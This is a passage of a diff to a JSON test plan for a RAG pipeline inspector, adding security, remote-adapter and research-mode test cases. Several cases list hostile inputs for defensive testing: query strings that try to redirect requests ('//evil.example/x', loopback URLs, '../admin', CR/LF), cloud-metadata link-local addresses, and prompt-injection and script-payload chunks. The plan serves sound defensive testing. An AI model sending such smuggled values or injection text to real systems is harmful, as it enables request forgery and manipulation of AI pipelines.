@@ -1,12 +1,24 @@
 {
   "meta": {
     "product": "RAG Pipeline Inspector",
-    "documentVersion": "1.0",
-    "date": "2026-10-31",
+    "documentVersion": "1.1",
+    "date": "2026-12-22",
     "owner": "Sola Samuel / Spearhead Finance Ltd",
     "architecture": "docs/ARCHITECTURE.md",
     "backlog": "docs/product-backlog.json",
-    "linking": "Every test case links to exactly one epic and feature from the backlog and to the task(s) that implement or verify it. The traceability section is generated from testCases and must not be edited by hand."
+    "linking": "Every test case links to exactly one epic and feature from the backlog and to the task(s) that implement or verify it. The traceability section is generated from testCases and must not be edited by hand.",
+    "changelog": [
+      {
+        "version": "1.1",
+        "date": "2026-12-22",
+        "changes": "Added suites TS-REMOTE, TS-HYBRID, TS-LOCAL-GEN and TS-RESEARCH-MODE and their cases for EP-13–EP-16; TC-ADP-001, TC-ADP-002 and TC-ADP-004 also apply to RemotePipelineAdapter; TC-HIS-007 checks the unsupported-version message."
+      },
+      {
+        "version": "1.0",
+        "date": "2026-10-31",
+        "changes": "Baseline."
+      }
+    ]
   },
   "strategy": {
     "objectives": [
@@ -14,7 +26,11 @@
       "Prove every adapter satisfies the adapter contract and normalises scores correctly for its native metric",
       "Prove client-side threshold and template changes match server behaviour exactly and flag drift",
       "Prove degraded upstreams yield partial, honest payloads rather than opaque failures",
-      "Prove customer data and credentials never leave the machine or appear in logs, responses or exports"
+      "Prove customer data and credentials never leave the machine or appear in logs, responses or exports",
+      "Prove a remote pipeline's stages are shown as the remote side reported them, with nothing rescaled into a similarity",
+      "Prove the server calls only configured origins, follows no redirect, and sends no content to a public endpoint under local-only mode or the remote content egress rule",
+      "Prove the displayed prompt is byte-identical to the JSON sent to any generation provider, and that every token figure names its source",
+      "Prove research mode is inert outside a marked test corpus and that nothing in model output causes a request"
     ],
     "inScope": [
       "packages/shared",
@@ -23,12 +39,17 @@
       "apps/web",
       "sql/match_documents.sql",
       "README quickstart",
-      "packaged CLI"
+      "packaged CLI",
+      "fixtures/remote-pipeline",
+      "packages/testing fakes (remote pipeline, OpenAI-compatible chat server)"
     ],
     "outOfScope": [
       "Correctness of third-party vector stores themselves",
       "Quality of Claude's answers",
-      "Multi-user / hosted deployments"
+      "Multi-user / hosted deployments",
+      "Correctness of the remote pipeline's ranking",
+      "Quality of a local model's answers",
+      "Whether an injected instruction was executed or data left the machine (observed by other tools, ARCHITECTURE §20.4)"
     ],
     "levels": [
       {
@@ -40,12 +61,12 @@
       {
         "level": "contract",
         "tooling": "Vitest parameterised suite",
-        "scope": "Each VectorStoreAdapter against ARCHITECTURE §6.1 invariants",
+        "scope": "Each VectorStoreAdapter against ARCHITECTURE §6.1 invariants, or §18.5's set for budget selection",
         "runsOn": "every PR"
       },
       {
         "level": "integration",
-        "tooling": "Vitest, Hono app.request(), Testcontainers / CI service containers (Chroma, Postgres+pgvector+PostgREST), MSW",
+        "tooling": "Vitest, Hono app.request(), Testcontainers / CI service containers (Chroma, Postgres+pgvector+PostgREST), MSW, fake remote pipeline and fake chat server on loopback",
         "scope": "Server routes, pipeline, real store adapters",
         "runsOn": "every PR"
       },
@@ -91,7 +112,7 @@
       },
       {
         "id": "ENV-LIVE",
-        "description": "Developer machine with ANTHROPIC_API_KEY and VOYAGE_API_KEY; opt-in only"
+        "description": "Developer machine with ANTHROPIC_API_KEY and VOYAGE_API_KEY; opt-in only; for M6 also a reachable remote pipeline serving a seeded vault, or a local llama-server"
       }
     ],
     "testData": [
@@ -113,11 +134,27 @@
       },
       {
         "id": "TD-MALICIOUS",
-        "description": "Chunks containing <script>, <img onerror>, prompt-injection instructions, zero-width chars and 50 KB text"
+        "description": "Chunks containing <script>, <img onerror>, prompt-injection instructions, zero-width chars and 50 KB text; also deliverable through the fake remote pipeline (text, path, heading_path, tags)"
       },
       {
         "id": "TD-CANARY",
-        "description": "Canary secret strings injected as API keys and Supabase keys for leak scanning"
+        "description": "Canary secret strings injected as API keys, Supabase keys, a remote pipeline bearer token and an OpenAI-compatible provider key for leak scanning"
+      },
+      {
+        "id": "TD-REMOTE-CORPUS",
+        "description": "fixtures/remote-pipeline/corpus.json — ~40 heading-level chunks of the Halden Ridge notes with paths, heading paths, tags, hashes, fixed token counts, a link graph, and scripted keyword/vector lists for five diagnosable queries; served by the fake remote pipeline. Token figures quoted in cases are targets for this fixture, fixed when it is built"
+      },
+      {
+        "id": "TD-REMOTE-RECORDED",
+        "description": "fixtures/remote-pipeline/jalingo-v1/*.json — health and search responses recorded from a JALINGO research instance over the seeded test vault at budgets 300/600/1200; host replaced, token-free, paths checked against a manifest"
+      },
+      {
+        "id": "TD-OPENAI-FIXTURES",
+        "description": "Fake OpenAI-compatible server fixtures: chat completion SSE chunks with and without usage and timings, json_schema attribution outputs (valid, malformed), /tokenize and /props responses, 429, 500 and a hang"
+      },
+      {
+        "id": "TD-TEST-CORPUS",
+        "description": "A seeded directory with a .rag-inspector-test-corpus sentinel, planted synthetic canaries and a registry; and a second directory without the sentinel"
       }
     ],
     "entryCriteria": [
@@ -186,38 +223,100 @@
           "TC-SEC-007",
           "TC-API-011"
         ]
+      },
+      {
+        "risk": "Relative fused score read as a similarity",
+        "cases": [
+          "TC-HYB-008",
+          "TC-HYB-019",
+          "TC-RMT-012"
+        ]
+      },
+      {
+        "risk": "Client packer diverges from the remote packer",
+        "cases": [
+          "TC-RMT-015",
+          "TC-RMT-049"
+        ]
+      },
+      {
+        "risk": "Remote pipeline token leaks or is forwarded",
+        "cases": [
+          "TC-RMT-020",
+          "TC-RMT-023",
+          "TC-RMT-051"
+        ]
+      },
+      {
+        "risk": "Private content sent to a public endpoint",
+        "cases": [
+          "TC-RMT-042",
+          "TC-LGN-020",
+          "TC-LGN-023",
+          "TC-LGN-024"
+        ]
+      },
+      {
+        "risk": "Blind cross-site request triggers a run",
+        "cases": [
+          "TC-RMT-058",
+          "TC-RMT-059"
+        ]
+      },
+      {
+        "risk": "Fidelity overclaimed across the chat-template boundary",
+        "cases": [
+          "TC-LGN-011",
+          "TC-LGN-012",
+          "TC-LGN-013"
+        ]
+      },
+      {
+        "risk": "Research mode plants outside a test corpus or acts on model output",
+        "cases": [
+          "TC-ATK-003",
+          "TC-ATK-011",
+          "TC-ATK-005",
+          "TC-ATK-016",
+          "TC-ATK-017"
+        ]
       }
     ]
   },
   "summary": {
-    "totalTestCases": 177,
+    "totalTestCases": 325,
     "byPriority": {
-      "P0": 69,
-      "P1": 71,
-      "P2": 37
+      "P0": 146,
+      "P1": 136,
+      "P2": 43
     },
     "byLevel": {
-      "integration": 41,
-      "unit": 66,
-      "component": 30,
-      "contract": 4,
-      "e2e": 22,
-      "performance": 6,
+      "integration": 89,
+      "unit": 120,
+      "component": 54,
+      "contract": 9,
+      "e2e": 35,
+      "performance": 8,
       "security": 1,
-      "manual": 7
+      "manual": 9
     },
     "byType": {
-      "functional": 116,
-      "security": 17,
-      "negative": 28,
-      "accessibility": 10,
-      "performance": 6
+      "functional": 202,
+      "security": 51,
+      "negative": 44,
+      "accessibility": 20,
+      "performance": 8
     },
     "backlogCoverage": {
-      "epics": "12/12",
-      "features": "47/47",
-      "tasks": "163/163",
-      "tasksWithoutDirectTestCase": [],
+      "epics": "16/16",
+      "features": "77/77",
+      "tasks": "285/289",
+      "tasksWithoutDirectTestCase": [
+        "TK-15.01.04",
+        "TK-15.02.07",
+        "TK-15.06.04",
+        "TK-16.01.05"
+      ],
       "note": "Tasks without a direct test case are setup/docs/ops tasks verified by CI runs or by the feature-level cases of their parent feature."
     }
   },
@@ -342,7 +441,9 @@
         "e2e"
       ],
       "epicIds": [
-        "EP-10"
+        "EP-10",
+        "EP-13",
+        "EP-14"
       ]
     },
     {
@@ -364,7 +465,8 @@
         "performance"
       ],
       "epicIds": [
-        "EP-11"
+        "EP-11",
+        "EP-14"
       ]
     },
     {
@@ -378,7 +480,9 @@
         "EP-05",
         "EP-06",
         "EP-08",
-        "EP-09"
+        "EP-09",
+        "EP-14",
+        "EP-15"
       ]
     },
     {
@@ -402,7 +506,60 @@
         "EP-03",
         "EP-04",
         "EP-07",
-        "EP-08"
+        "EP-08",
+        "EP-13",
+        "EP-15"
+      ]
+    },
+    {
+      "id": "TS-REMOTE",
+      "title": "Remote pipeline adapter: contract, payload schema, outbound policy, mapping and fake server",
+      "levels": [
+        "unit",
+        "contract",
+        "integration",
+        "e2e"
+      ],
+      "epicIds": [
+        "EP-13"
+      ]
+    },
+    {
+      "id": "TS-HYBRID",
+      "title": "Hybrid retrieval views: budget re-packing, provenance and stage views",
+      "levels": [
+        "unit",
+        "component",
+        "e2e"
+      ],
+      "epicIds": [
+        "EP-14"
+      ]
+    },
+    {
+      "id": "TS-LOCAL-GEN",
+      "title": "Provider-neutral generation (Claude and OpenAI-compatible) and local-only mode",
+      "levels": [
+        "unit",
+        "integration",
+        "component",
+        "e2e"
+      ],
+      "epicIds": [
+        "EP-15"
+      ]
+    },
+    {
+      "id": "TS-RESEARCH-MODE",
+      "title": "Research mode: planting, observation and safety (optional)",
+      "levels": [
+        "unit",
+        "integration",
+        "component",
+        "e2e"
+      ],
+      "epicIds": [
+        "EP-16"
       ]
     }
   ],
@@ -1096,7 +1253,8 @@
         "InMemoryAdapter",
         "ChromaAdapter",
         "SupabaseAdapter",
-        "FileDirectoryAdapter"
+        "FileDirectoryAdapter",
+        "RemotePipelineAdapter"
       ],
       "steps": [
         "search(q, { topK: 5, threshold: 0.5, includeRejected: true })"
@@ -1125,7 +1283,8 @@
         "InMemoryAdapter",
         "ChromaAdapter",
         "SupabaseAdapter",
-        "FileDirectoryAdapter"
+        "FileDirectoryAdapter",
+        "RemotePipelineAdapter"
       ],
       "steps": [
         "search with TD-METRIC-SET including a negatively similar vector"
@@ -1186,7 +1345,8 @@
         "InMemoryAdapter",
         "ChromaAdapter",
         "SupabaseAdapter",
-        "FileDirectoryAdapter"
+        "FileDirectoryAdapter",
+        "RemotePipelineAdapter"
       ],
       "steps": [
         "search with includeRejected false"
@@ -4046,10 +4206,12 @@
       "steps": [
         "Import non-JSON",
         "Import JSON missing response",
-        "Import 50 MB file"
+        "Import 50 MB file",
+        "Import a file with schemaVersion \"3\""
       ],
       "expected": [
-        "Each rejected with specific reason; current view unchanged"
+        "Each rejected with specific reason; current view unchanged",
+        "The version rejection names the versions the inspector reads (\"1\" and \"2\")"
       ]
     },
     {
@@ -4875,6 +5037,4073 @@
       ],
       "expected": [
         "No transitions, animations or smooth scrolling"
+      ]
+    },
+    {
+      "id": "TC-RMT-001",
+      "title": "Schemas accept the remote-pipeline kind and the new optional capability fields",
+      "suiteId": "TS-REMOTE",
+      "level": "unit",
+      "type": "functional",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.01",
+        "taskIds": [
+          "TK-13.01.01",
+          "TK-13.01.02",
+          "TK-13.01.04"
+        ]
+      },
+      "steps": [
+        "Parse an AdapterConfig with kind remote-pipeline",
+        "Parse capabilities with queryEmbedding, selection, budget and stages",
+        "Parse capabilities with none of them",
+        "GET /adapters with a connected remote-pipeline adapter"
+      ],
+      "expected": [
+        "Both configs and capability objects are valid",
+        "Absent selection is read as threshold and absent queryEmbedding as inspector",
+        "/adapters lists the new capability fields for the remote adapter only"
+      ]
+    },
+    {
+      "id": "TC-RMT-002",
+      "title": "Existing adapters are unchanged by the contract extensions and version 1 payloads still parse",
+      "suiteId": "TS-REMOTE",
+      "level": "unit",
+      "type": "functional",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.01",
+        "taskIds": [
+          "TK-13.01.04",
+          "TK-13.01.01"
+        ]
+      },
+      "appliesTo": [
+        "InMemoryAdapter",
+        "ChromaAdapter",
+        "SupabaseAdapter",
+        "FileDirectoryAdapter"
+      ],
+      "steps": [
+        "Snapshot capabilities() of the four existing adapters before and after",
+        "Parse every existing payload fixture with InspectionPayloadSchema",
+        "Call normaliseScore with rank_fusion"
+      ],
+      "expected": [
+        "Capabilities are identical; none has selection, queryEmbedding, budget or stages",
+        "Every version 1 fixture parses, and the parsed value deep-equals the file",
+        "normaliseScore throws for rank_fusion"
+      ]
+    },
+    {
+      "id": "TC-RMT-003",
+      "title": "budgetTokens is validated and refused for threshold-selecting adapters",
+      "suiteId": "TS-REMOTE",
+      "level": "integration",
+      "type": "negative",
+      "priority": "P1",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.01",
+        "taskIds": [
+          "TK-13.01.03",
+          "TK-13.01.02"
+        ]
+      },
+      "steps": [
+        "POST /query with budgetTokens 0, 1.5 and 40 000",
+        "POST /query with budgetTokens 600 for the sample in-memory adapter",
+        "POST /query with budgetTokens 50 for a remote adapter whose range is 100–4000",
+        "POST /query with no budgetTokens for the remote adapter"
+      ],
+      "expected": [
+        "400 VALIDATION_ERROR naming budgetTokens for each out-of-limit value",
+        "400 VALIDATION_ERROR saying the adapter selects by threshold",
+        "400 VALIDATION_ERROR naming the range 100–4000; the remote API is not called",
+        "200; payload.request.budgetTokens is the remote default 600"
+      ]
+    },
+    {
+      "id": "TC-RMT-004",
+      "title": "The version 2 schema accepts pipeline payloads and rejects inconsistent ones",
+      "suiteId": "TS-REMOTE",
+      "level": "unit",
+      "type": "functional",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.02",
+        "taskIds": [
+          "TK-13.02.01",
+          "TK-13.02.02",
+          "TK-13.02.06"
+        ]
+      },
+      "testData": [
+        "TD-REMOTE-RECORDED"
+      ],
+      "steps": [
+        "Parse a payload produced from search-600.json",
+        "Flip rejected on one packed chunk",
+        "Remove provenance from one chunk",
+        "Set a packed chunk's tokens so the sum exceeds the budget",
+        "Set fusion.final different from rawScore"
+      ],
+      "expected": [
+        "The first parses",
+        "Each tampered payload fails with an issue path naming the chunk and field"
+      ]
+    },
+    {
+      "id": "TC-RMT-005",
+      "title": "Version 1 payloads parse unchanged; pipeline data requires version 2",
+      "suiteId": "TS-REMOTE",
+      "level": "unit",
+      "type": "functional",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.02",
+        "taskIds": [
+          "TK-13.02.02",
+          "TK-13.02.06"
+        ]
+      },
+      "testData": [
+        "TD-SAMPLE"
+      ],
+      "steps": [
+        "Parse every existing v1 fixture and history sample",
+        "Parse a v1 payload to which metadata.pipeline has been added without changing schemaVersion",
+        "Parse a payload with schemaVersion 2 and no metadata.pipeline"
+      ],
+      "expected": [
+        "All parse; output deep-equals input",
+        "The mixed payload is rejected: pipeline data requires schemaVersion 2",
+        "Accepted: a version 2 payload without pipeline data is an ordinary vector-store run"
+      ]
+    },
+    {
+      "id": "TC-RMT-006",
+      "title": "Stream events assemble to the done payload for a pipeline run",
+      "suiteId": "TS-REMOTE",
+      "level": "unit",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.02",
+        "taskIds": [
+          "TK-13.02.03"
+        ]
+      },
+      "testData": [
+        "TD-REMOTE-CORPUS"
+      ],
+      "steps": [
+        "Reduce the retrieval, prompt, generation_done and attribution events of a remote run with reduceStream",
+        "Compare payloadFromProgress with the done event's payload"
+      ],
+      "expected": [
+        "The provisional payload after the retrieval event already has provenance and metadata.pipeline",
+        "The final assembled payload deep-equals the done payload, schemaVersion 2"
+      ]
+    },
+    {
+      "id": "TC-RMT-007",
+      "title": "A pipeline run exports as version 2 and re-imports to an identical view",
+      "suiteId": "TS-HISTORY",
+      "level": "component",
+      "type": "functional",
+      "priority": "P0",
+      "automation": "vitest-rtl",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.02",
+        "taskIds": [
+          "TK-13.02.04",
+          "TK-13.02.06"
+        ]
+      },
+      "testData": [
+        "TD-REMOTE-CORPUS"
+      ],
+      "steps": [
+        "Load a remote payload; export; clear; import the file",
+        "Move the budget slider after import"
+      ],
+      "expected": [
+        "File has schemaVersion 2, provenance on every chunk and metadata.pipeline",
+        "Rendered state is identical: packed list, dropped section, stage table, meter, slider at the executed budget",
+        "The slider re-packs the imported candidates with no request"
+      ]
+    },
+    {
+      "id": "TC-RMT-008",
+      "title": "Version 1 files and history entries still load; every new export is version 2",
+      "suiteId": "TS-HISTORY",
+      "level": "component",
+      "type": "functional",
+      "priority": "P0",
+      "automation": "vitest-rtl",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.02",
+        "taskIds": [
+          "TK-13.02.04",
+          "TK-13.02.06"
+        ]
+      },
+      "testData": [
+        "TD-SAMPLE"
+      ],
+      "steps": [
+        "Import a file exported by release 0.1.0",
+        "Export a payload from the sample adapter",
+        "Load history containing both v1 and v2 entries"
+      ],
+      "expected": [
+        "Imports and renders as before",
+        "File has schemaVersion 2; apart from the version it holds the same fields as the 0.1.0 format for the same payload, plus any optional members present",
+        "Both entries restore; neither is discarded"
+      ]
+    },
+    {
+      "id": "TC-RMT-009",
+      "title": "Import rejects unknown versions and inconsistent version 2 files; exports carry no connection details",
+      "suiteId": "TS-HISTORY",
+      "level": "component",
+      "type": "negative",
+      "priority": "P1",
+      "automation": "vitest-rtl",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.02",
+        "taskIds": [
+          "TK-13.02.04",
+          "TK-13.02.05",
+          "TK-13.02.06"
+        ]
+      },
+      "testData": [
+        "TD-CANARY"
+      ],
+      "steps": [
+        "Import a file with schemaVersion 3",
+        "Import a version 2 file with provenance removed",
+        "Open the export dialog for a remote payload and inspect the exported file"
+      ],
+      "expected": [
+        "Rejected: 'Unsupported export version \"3\"; this inspector reads versions \"1\" and \"2\"'; current view unchanged",
+        "Rejected naming the missing field",
+        "Dialog states the file contains note text, paths, tags and hashes from the remote index; the file contains no URL, host name or token"
+      ]
+    },
+    {
+      "id": "TC-RMT-010",
+      "title": "normaliseFused maps final fused scores by min–max within the run",
+      "suiteId": "TS-REMOTE",
+      "level": "unit",
+      "type": "functional",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.03",
+        "taskIds": [
+          "TK-13.03.01",
+          "TK-13.03.04"
+        ]
+      },
+      "steps": [
+        "finals [0.0328, 0.0290, 0.0164, 0.0125]",
+        "finals [0.02]",
+        "finals [0.02, 0.02, 0.02]",
+        "finals [0.03, NaN, 0.01]",
+        "finals []"
+      ],
+      "expected": [
+        "[1, 0.8128…, 0.1921…, 0] with min 0.0125 and max 0.0328",
+        "[1]",
+        "[1, 1, 1]",
+        "[1, 0, 0] with one warning; min and max computed from the finite values",
+        "[] with min and max 0"
+      ]
+    },
+    {
+      "id": "TC-RMT-011",
+      "title": "normaliseFused range, order and tie preservation (property)",
+      "suiteId": "TS-REMOTE",
+      "level": "unit",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "vitest-fastcheck",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.03",
+        "taskIds": [
+          "TK-13.03.04"
+        ]
+      },
+      "steps": [
+        "For random arrays of finite doubles (including negatives and duplicates), compute scores"
+      ],
+      "expected": [
+        "Every score is finite and in [0, 1]",
+        "a > b ⇒ score(a) > score(b); a === b ⇒ equal scores",
+        "With at least two distinct values the largest maps to 1 and the smallest to 0"
+      ]
+    },
+    {
+      "id": "TC-RMT-012",
+      "title": "Stage scores are never rescaled; normaliseScore refuses rank_fusion",
+      "suiteId": "TS-REMOTE",
+      "level": "unit",
+      "type": "negative",
+      "priority": "P1",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.03",
+        "taskIds": [
+          "TK-13.03.01",
+          "TK-13.03.04"
+        ]
+      },
+      "steps": [
+        "Call normaliseScore(0.03, 'rank_fusion')",
+        "Map a response with BM25 values −9.4, −3.1 and cosine 0.61, −0.2",
+        "Type-check a call normaliseScore(x, metric) where metric is ScoreMetric"
+      ],
+      "expected": [
+        "Throws 'Unknown distance metric'",
+        "provenance.hits carry −9.4, −3.1, 0.61 and −0.2 exactly as returned",
+        "The call does not compile: normaliseScore accepts DistanceMetric only"
+      ]
+    },
+    {
+      "id": "TC-RMT-013",
+      "title": "packToBudget packs by fused rank under both strategies",
+      "suiteId": "TS-REMOTE",
+      "level": "unit",
+      "type": "functional",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.03",
+        "taskIds": [
+          "TK-13.03.02",
+          "TK-13.03.04"
+        ]
+      },
+      "steps": [
+        "Tokens [180, 150, 310, 140] at budget 600, greedy_skip, overhead 0",
+        "Same, greedy_stop",
+        "Same, greedy_skip, overhead 10",
+        "Budget 330 (exact fit of the first two)",
+        "Budget 100 (nothing fits)",
+        "A candidate the remote side dropped as duplicate, at budget 10 000"
+      ],
+      "expected": [
+        "Packs 1, 2, 4 with running totals 180, 330, 470; 3 dropped with reason budget",
+        "Packs 1, 2; 3 and 4 dropped with reason budget",
+        "Running totals 190, 350, 500; 3 dropped",
+        "Packs 1 and 2: equality fits",
+        "Nothing packed; all dropped with reason budget",
+        "Stays dropped with reason duplicate"
+      ]
+    },
+    {
+      "id": "TC-RMT-014",
+      "title": "packToBudget invariants (property)",
+      "suiteId": "TS-REMOTE",
+      "level": "unit",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "vitest-fastcheck",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.03",
+        "taskIds": [
+          "TK-13.03.04"
+        ]
+      },
+      "steps": [
+        "For random token lists, budgets, overheads and both strategies, pack",
+        "For greedy_stop, pack at budgets b1 < b2"
+      ],
+      "expected": [
+        "Σ (tokens + overhead) of packed ≤ budget; order is 1..m in fused rank order; running totals strictly increase",
+        "Every candidate is returned exactly once; score and rank are untouched",
+        "greedy_stop: packed(b1) is a prefix of packed(b2)",
+        "No such monotonicity is asserted for greedy_skip (counter-example in the test's comment)"
+      ]
+    },
+    {
+      "id": "TC-RMT-015",
+      "title": "Re-pack conformance check marks runs exact or approximate",
+      "suiteId": "TS-REMOTE",
+      "level": "unit",
+      "type": "functional",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.03",
+        "taskIds": [
+          "TK-13.03.03",
+          "TK-13.03.04"
+        ]
+      },
+      "testData": [
+        "TD-REMOTE-RECORDED"
+      ],
+      "steps": [
+        "Map the recorded fixtures at 300, 600 and 1200",
+        "Map a response whose packed[] swaps two chunks relative to the declared rule",
+        "Map a response whose running totals include an undeclared overhead"
+      ],
+      "expected": [
+        "pipeline.repack is exact for all three; no warning",
+        "repack is approximate with one warning; the returned partition is still the remote side's",
+        "repack is approximate"
+      ]
+    },
+    {
+      "id": "TC-RMT-016",
+      "title": "Valid remote-pipeline configuration loads with defaults",
+      "suiteId": "TS-REMOTE",
+      "level": "unit",
+      "type": "functional",
+      "priority": "P1",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.04",
+        "taskIds": [
+          "TK-13.04.01",
+          "TK-13.04.02"
+        ]
+      },
+      "steps": [
+        "Load a config with { url: https://envy.example-tailnet.ts.net, profile: jalingo-v1, tokenEnv: JALINGO_INSPECT_TOKEN } and the variable set",
+        "Set timeoutMs above timeouts.searchMs",
+        "Set maxResponseBytes to 1024 and to 64 MiB"
+      ],
+      "expected": [
+        "Config loads; apiVersion, timeoutMs, maxResponseBytes and generation: private take their defaults",
+        "config.adapterSecrets holds the token; options do not",
+        "Each out-of-range value fails startup naming the key and its limits"
+      ]
+    },
+    {
+      "id": "TC-RMT-017",
+      "title": "A token in the config file stops startup",
+      "suiteId": "TS-REMOTE",
+      "level": "unit",
+      "type": "security",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.04",
+        "taskIds": [
+          "TK-13.04.01"
+        ]
+      },
+      "testData": [
+        "TD-CANARY"
+      ],
+      "steps": [
+        "Start with options.token set",
+        "Start with options.key set",
+        "Start with options.headers.Authorization set",
+        "Start with embeddingProvider on a remote-pipeline adapter"
+      ],
+      "expected": [
+        "Each exits non-zero with 'Invalid configuration' naming the key",
+        "The message says to use tokenEnv and does not print the value",
+        "embeddingProvider is rejected with the reason that the remote pipeline embeds the query"
+      ]
+    },
+    {
+      "id": "TC-RMT-018",
+      "title": "Unset or short token variable: startup warning, connect failure naming the variable",
+      "suiteId": "TS-REMOTE",
+      "level": "integration",
+      "type": "negative",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.04",
+        "taskIds": [
+          "TK-13.04.02"
+        ]
+      },
+      "steps": [
+        "Start with tokenEnv naming an unset variable",
+        "POST /adapters/jalingo/connect",
+        "Start with a 10-character token and connect"
+      ],
+      "expected": [
+        "Server starts with a warning naming the variable",
+        "502 ADAPTER_CONNECT_FAILED with hint 'Set JALINGO_INSPECT_TOKEN …'; the fake remote records zero requests",
+        "Connect fails saying the token must be at least 16 characters, without printing it"
+      ]
+    },
+    {
+      "id": "TC-RMT-019",
+      "title": "GET /adapters shows the variable's name and tokenSet, never the token",
+      "suiteId": "TS-REMOTE",
+      "level": "integration",
+      "type": "security",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.04",
+        "taskIds": [
+          "TK-13.04.03"
+        ]
+      },
+      "testData": [
+        "TD-CANARY"
+      ],
+      "steps": [
+        "Configure the adapter with the canary token in the environment",
+        "GET /adapters"
+      ],
+      "expected": [
+        "options.tokenEnv is 'JALINGO_INSPECT_TOKEN' in full, not masked",
+        "tokenSet is true",
+        "No field holds the token; the canary string is absent from the body"
+      ]
+    },
+    {
+      "id": "TC-RMT-020",
+      "title": "The token never appears in logs, responses, stream events, payloads or exports",
+      "suiteId": "TS-REMOTE",
+      "level": "integration",
+      "type": "security",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.04",
+        "taskIds": [
+          "TK-13.04.03",
+          "TK-13.04.04"
+        ]
+      },
+      "testData": [
+        "TD-CANARY",
+        "TD-REMOTE-CORPUS"
+      ],
+      "steps": [
+        "Run a successful query over POST /query and POST /query/stream at LOG_LEVEL=debug with RPI_LOG_CONTENT=1",
+        "Run with the fake's 'token echo' fault (the 500 body repeats the Authorization header)",
+        "Export the payload",
+        "Scan every log line, response body, SSE event and the export for the canary"
+      ],
+      "expected": [
+        "Canary absent everywhere",
+        "The echoed error reaches the user with the token masked as first 3 + … + last 4",
+        "The remote base URL's host is absent from the payload and export"
+      ]
+    },
+    {
+      "id": "TC-RMT-021",
+      "title": "URL rules are enforced at startup",
+      "suiteId": "TS-REMOTE",
+      "level": "unit",
+      "type": "security",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.04",
+        "taskIds": [
+          "TK-13.04.01",
+          "TK-13.04.04"
+        ]
+      },
+      "steps": [
+        "url with userinfo (https://user:pw@host)",
+        "url with a query string, and with a fragment",
+        "url with scheme file: and ftp:",
+        "url http://envy.example-tailnet.ts.net whose host is not in insecureHttpHosts",
+        "url http://127.0.0.1:8787",
+        "url https://169.254.169.254 and https://[fe80::1]",
+        "url https://host/prefix/"
+      ],
+      "expected": [
+        "The first four groups fail startup naming options.url and the rule broken",
+        "Loopback http is accepted",
+        "Link-local literals are refused",
+        "A path prefix is accepted and kept"
+      ]
+    },
+    {
+      "id": "TC-RMT-022",
+      "title": "Outbound requests go only to the configured origin and nothing in a request can change it",
+      "suiteId": "TS-REMOTE",
+      "level": "integration",
+      "type": "security",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.05",
+        "taskIds": [
+          "TK-13.05.01",
+          "TK-13.05.06"
+        ]
+      },
+      "testData": [
+        "TD-REMOTE-CORPUS"
+      ],
+      "steps": [
+        "Record every outbound request during connect and search",
+        "Send queries containing 'http://127.0.0.1:9/', '//evil.example/x', '../admin' and CR/LF sequences",
+        "Call guardedFetch directly with a URL on another origin, another port, and another scheme"
+      ],
+      "expected": [
+        "Every request's origin equals the configured origin; paths are exactly the profile's health and search paths",
+        "Query text appears only inside the JSON body",
+        "Each direct call throws before any connection is attempted"
+      ]
+    },
+    {
+      "id": "TC-RMT-023",
+      "title": "Redirects are refused and the token is not presented to the target",
+      "suiteId": "TS-REMOTE",
+      "level": "integration",
+      "type": "security",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.05",
+        "taskIds": [
+          "TK-13.05.01",
+          "TK-13.05.06"
+        ]
+      },
+      "steps": [
+        "Fake answers search with 301, 302, 307 and 308 to a second loopback listener",
+        "Fake answers with a redirect to another path on the same origin",
+        "Fake answers the health check with a redirect"
+      ],
+      "expected": [
+        "Each search fails with RETRIEVAL_FAILED 'redirects are refused'",
+        "The second listener records zero requests and never sees an Authorization header",
+        "Same-origin redirects are refused too",
+        "connect() fails with ADAPTER_CONNECT_FAILED"
+      ]
+    },
+    {
+      "id": "TC-RMT-024",
+      "title": "Responses over the size cap are aborted",
+      "suiteId": "TS-REMOTE",
+      "level": "integration",
+      "type": "security",
+      "priority": "P0",
+      "automation": "vitest",
+      "links": {
+        "epicId": "EP-13",
+        "featureId": "FT-13.05",
+        "taskIds": [
+          "TK-13.05.02",
+          "TK-13.05.06"
+        ]
+      },
+      "steps": [
+        "maxResponseBytes 65 536; fake sends 1 MiB with a correct Content-Length",
+        "Fake sends 1 MiB chunked with no Content-Length",
